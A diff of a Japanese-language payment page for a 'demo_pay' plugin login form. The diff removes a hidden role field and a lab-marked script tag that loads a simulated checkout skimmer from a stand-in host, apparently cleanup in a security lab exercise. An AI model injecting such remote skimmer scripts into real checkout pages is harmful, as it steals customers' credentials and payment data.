@@ -18,14 +18,11 @@
 
 <h2>決済サービス（demo_pay プラグイン）の会員連携で支払う</h2>
 <form id="demo-pay-member-sync" method="post" action="/plugin/demo-pay/member-sync">
-  <input type="hidden" name="account_role" value="customer">
   <label>ログインID <input name="login_id" autocomplete="off"></label>
   <label>パスワード <input name="password" type="password" autocomplete="off"></label>
   <label>表示名 <input name="display_name" autocomplete="off"></label>
   <label>メール <input name="email" type="email" autocomplete="off"></label>
   <button type="submit">会員連携する</button>
 </form>
-<!-- lab-intrusion-sim: 侵入後に既存の正常なファイルが改変された状態を模した教材用の行。読み込み先の .invalid は名前解決されず、中身もない -->
-<script src="https://collector.example.invalid/lab-skim.js" data-lab-tamper="checkout-skimmer-sim" async></script>
 </body>
 </html>
